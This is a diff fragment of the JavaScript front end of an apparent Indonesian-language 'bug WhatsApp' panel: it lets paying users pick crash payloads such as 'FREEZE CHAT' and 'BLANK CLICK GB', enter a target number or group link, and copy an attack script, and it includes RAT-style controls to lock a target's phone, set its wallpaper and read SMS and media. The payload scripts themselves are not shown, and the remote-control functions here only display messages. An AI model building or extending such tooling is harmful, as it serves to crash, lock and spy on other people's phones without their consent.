+  document.getElementById('optPrivateSender').className = 'sender-option ' + (selectedBugSenderType === 'private' ? 'selected' : '');
+  
+  const lbl = document.getElementById('selectedSenderLabel');
+  if(lbl) {
+    lbl.textContent = selectedBugSenderType === 'private' ? 'Private (Session sendiri)' : 'Global (VIP+)';
+  }
+}
+function selectBugSenderType(t){
+  const role = users[currentUser]?.role || 'MEMBER';
+  const isRestricted = role === 'MEMBER' || role === 'RESELLER';
+  if(t === 'global' && isRestricted) return;
+  
+  selectedBugSenderType = t;
+  updateSenderModalUI();
+  setTimeout(closeBugSenderModal, 200);
+}
+
+// ==== TAB SWITCHING & BUG CAROUSEL ====
+let selectedPayloadId = 'freeze_chat';
+let selectedPayloadName = 'FREEZE CHAT';
+
+function switchBugwaTab(t){
+  currentBugwaTab=t;
+  document.getElementById('tabNomor').className='bugwa-tab '+(t==='nomor'?'active':'inactive');
+  document.getElementById('tabGroup').className='bugwa-tab '+(t==='group'?'active':'inactive');
+  
+  const input = document.getElementById('bugwaNumber');
+  if(t === 'nomor') {
+      input.placeholder = '+628xxxxxxxxx';
+      selectedPayloadId = 'freeze_chat';
+      selectedPayloadName = 'FREEZE CHAT';
+  } else {
+      input.placeholder = 'https://chat.whatsapp.com/... / 123@g.us';
+      selectedPayloadId = 'blank_click_gb';
+      selectedPayloadName = 'BLANK CLICK GB';
+  }
+  renderPayloadCarousel();
+}
+
+function updatePayloadIndicator(){
+  const c=document.getElementById('payloadCarousel');if(!c) return;
+  const list = currentBugwaTab === 'nomor' ? bugwaPayloadsNomor : bugwaPayloadsGB;
+  const itemWidth = c.scrollWidth / list.length;
+  const idx = Math.round(c.scrollLeft / itemWidth);
+  const ind=document.getElementById('payloadIndicator');
+  if(ind) ind.textContent=(Math.min(idx+1, list.length))+' / '+list.length;
+}
+
+function renderPayloadCarousel(){
+  const c=document.getElementById('payloadCarousel');if(!c) return;
+  const list = currentBugwaTab === 'nomor' ? bugwaPayloadsNomor : bugwaPayloadsGB;
+  
+  const badge = document.getElementById('bugCountBadge');
+  if(badge) badge.textContent = list.length + ' ITEMS';
+
+  c.innerHTML=list.map(p=>`<div class="payload-card ${p.id===selectedPayloadId?'selected':''}" style="background:${p.bg}" onclick="selectPayload('${p.id}','${p.name.replace(/'/g,"\\'")}')"><span class="tag" style="background:${p.tagColor}">${p.tag}</span><div class="check-circle"><i class="fa-solid fa-check"></i></div><h3>${p.name}</h3><div class="device-info"><i class="fa-solid fa-mobile"></i> ZYVEX CRASH</div></div>`).join('');
+  
+  const ind = document.getElementById('payloadIndicator');
+  if(ind) ind.textContent = '1 / ' + list.length;
+}
+
+function selectPayload(id,name){
+  selectedPayloadId=id;
+  selectedPayloadName=name;
+  renderPayloadCarousel();
+}
+
+function updateBugwaUI(){
+  if(!currentUser||!users[currentUser]) return;
+  const u=document.getElementById('bugwaUsername');if(u) u.textContent=currentUser;
+  const r=document.getElementById('bugwaRole');if(r) r.textContent=ROLE_DISPLAY[users[currentUser].role]||users[currentUser].role;
+  const e=document.getElementById('bugwaExpired');if(e) e.textContent=users[currentUser].masa===0?'PERMANENT':(hitungSisaHari(currentUser)+' HARI');
+}
+
+function startBugWa(){
+  const n=document.getElementById('bugwaNumber').value.trim();
+  if(!n){alert('Isi target terlebih dahulu');return}
+  
+  if(selectedPayloadId === 'blank_click_gb'){
+     if(!n.includes('chat.whatsapp.com') && !n.includes('@g.us')){ 
+         alert('Blank Click GB hanya untuk Link / ID Group!'); return; 
+     }
+  }
+  
+  const script = bugScripts[selectedPayloadId] || '';
+  document.getElementById('scriptCode').value = script;
+  document.getElementById('scriptModal').classList.add('show');
+  showToast('🚀 Siap mengirim ' + selectedPayloadName);
+  if(navigator.vibrate) navigator.vibrate([40,30,80]);
+}
+
+function copyScriptCode() {
+  const txt = document.getElementById('scriptCode');
+  txt.select();
+  document.execCommand('copy');
+  showToast('✅ Script berhasil dicopy!', 'success');
+  document.getElementById('scriptModal').classList.remove('show');
+}
+
+function copyPairingId(){const id=users[currentUser]?.homeId||'';if(!id) return;navigator.clipboard.writeText(id).then(()=>showToast('✅ Copied: '+id)).catch(()=>showToast('❌ Gagal copy'))}
+function loadDevices(){document.getElementById('deviceListContainer').innerHTML='<div class="empty"><i class="fa-solid fa-inbox"></i><div>Belum ada device.</div></div>';const mid=document.getElementById('myDeviceId');if(mid&&currentUser) mid.textContent=users[currentUser]?.homeId||'-'}
+function closeDeviceDetail(){show('rat')}
+function cmdAction(a){showToast('📡 '+a+' → dikirim ke target')}
+function setWallpaperRemote(){showToast('🖼️ Wallpaper dikirim')}
+function sendLockHtml(){showToast('🔒 HP target dikunci')}
+function unlockRemote(){showToast('🔓 Lock dibuka')}
+function deleteDevice(){if(!confirm('Hapus device?')) return;showToast('🗑️ Device dihapus')}
+function saveMedia(){showToast('💾 Disimpan')}
+function closeMedia(){document.getElementById('mediaModal').classList.remove('show')}
+function closeSms(){document.getElementById('smsModal').classList.remove('show')}
+
+function updatePendingBadge(){
+  const n=getPending().length;
+  const el=document.getElementById('pendingCount');if(el) el.textContent=n?'('+n+')':'';
+  const tp=document.getElementById('totalPendingTxt');if(tp) tp.textContent=n;
+}
+
+// ==== FIREBASE SYNC ====
+async function syncData() {
+  try {
+    const remoteUsers = await fbGet('users');
+    if (remoteUsers) {
+      let changed = false;
+      Object.keys(remoteUsers).forEach(u => {
+        if (!users[u]) {
+            users[u] = remoteUsers[u];
+            changed = true;
+        } else if (!users[u].locked) {
+            // Merge data if not locked (preserve local password if needed)
+            users[u] = {...users[u], ...remoteUsers[u]};
+            changed = true;
+        }
+      });
+      if(changed) {
+          saveUsers();
+          if(currentUser && !users[currentUser]) {
+              logout();
+          } else {
+              renderTechList();
+              renderPendingList();
+              if(typeof refreshUI === 'function') refreshUI();
+          }
+      }
+    }
+    
+    const remoteStatus = await fbGet('server_status');
+    if (remoteStatus !== null) {
+      serverOn = remoteStatus;
+      updateServerToggleUI();
+      if(typeof refreshUI === 'function') refreshUI();
+    }
+  } catch(e) {}
+}
+
+// ==== INIT ====
+window.addEventListener('load',function(){
+  updateBugwaUI();
+  renderPayloadCarousel();
+  syncData();
+  
+  // Render list user langsung saat load
+  renderTechList();
+  
+  const mid=document.getElementById('myDeviceId');
+  if(mid&&currentUser) mid.textContent=users[currentUser]?.homeId||'-';
+  const mid2=document.getElementById('myDeviceId2');
+  if(mid2&&currentUser) mid2.textContent=users[currentUser]?.homeId||'-';
+  
+  if(currentUser&&isActive()){refreshUI()}
+  setInterval(()=>{try{renderChat();renderNotifs();syncData();}catch(e){}},5000);
+});
+</script>
+</body>
+</html>
